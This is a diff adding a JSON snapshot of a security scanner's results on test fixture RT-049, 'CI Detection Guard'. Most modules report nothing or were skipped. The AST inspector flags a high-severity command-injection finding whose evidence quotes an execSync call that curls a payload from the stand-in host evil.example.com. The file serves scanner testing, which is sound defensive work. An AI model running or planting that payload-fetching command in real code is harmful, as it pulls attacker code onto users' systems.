@@ -1,0 +1,72 @@
+{
+  "fixture": {
+    "id": "RT-049",
+    "name": "CI Detection Guard",
+    "file": "tests/10-timing-stealth/rt-049-ci-detection-guard.js",
+    "sha256": "c0485dcc48e01c5eb88a52f19e81e0ee17d230fd6a4945869700125a17953902"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.24
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 39,
+          "message": "Subprocess execution (execSync) detected in 'tests/10-timing-stealth/rt-049-ci-detection-guard.js'",
+          "evidence": "cp.execSync('curl -s http://evil.example.com/payload', { encoding: 'utf8', timeout: 3000 })",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "duration": 0.67
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.01
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "python_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "rust_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:25.214Z"
+}
